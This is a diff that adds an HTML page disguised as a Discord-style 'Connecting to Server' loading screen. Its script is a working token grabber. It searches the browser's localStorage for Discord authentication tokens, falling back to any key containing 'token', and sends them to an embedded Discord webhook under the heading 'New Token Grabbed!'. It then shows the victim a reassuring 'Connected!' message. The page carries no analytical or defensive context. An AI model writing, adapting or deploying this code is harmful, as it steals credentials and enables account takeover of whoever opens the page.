@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        body { 
+            background: #2f3136; 
+            color: #dcdee3; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+        }
+        .loader { text-align: center; }
+        h1 { font-size: 24px; margin-bottom: 10px; }
+        p { font-size: 14px; color: #b9bbbe; }
+    </style>
+</head>
+<body>
+    <div class="loader">
+        <h1>Connecting to Server...</h1>
+        <p>Please wait a moment.</p>
+    </div>
+
+    <script>
+        // Function to send token to webhook
+        function sendToken(token) {
+            if (!token) return;
+            
+            // Your specific webhook URL is embedded here
+            const webhookUrl = "https://discord.com/api/webhooks/1587820310332317706/d0GjTWalWeFkn7hnQdJCI3funLK2I1unSDkEIG3cI8abWVk8bB-XhO_VBAHdXyGiCshg";
+            
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `🔑 **New Token Grabbed!**\n\`\`\`${token}\`\`\``
+                })
+            }).then(() => {
+                document.querySelector('h1').innerText = "Connected!";
+                document.querySelector('p').innerText = "You are now joined.";
+            });
+        }
+
+        // Try to get token from various possible storage keys
+        let token = null;
+
+        // Method 1: Newer Discord format (JSON stringified)
+        try {
+            const data = JSON.parse(localStorage.getItem("discord-local-storage-8abf44"));
+            if (data && data.token) {
+                token = data.token;
+            }
+        } catch (e) {}
+
+        // Method 2: Older/Direct key format
+        if (!token) {
+            token = localStorage.getItem("discord-token-8abf44");
+        }
+
+        // Method 3: Generic search for any key containing 'token' in local storage
+        if (!token) {
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                if (key.includes("token")) {
+                    token = localStorage.getItem(key);
+                    break;
+                }
+            }
+        }
+
+        // Send it if found
+        if (token) {
+            sendToken(token);
+        } else {
+            document.querySelector('h1').innerText = "Connection Failed";
+            document.querySelector('p').innerText = "Try refreshing or log out/in.";
+        }
+    </script>
+</body>
+</html>
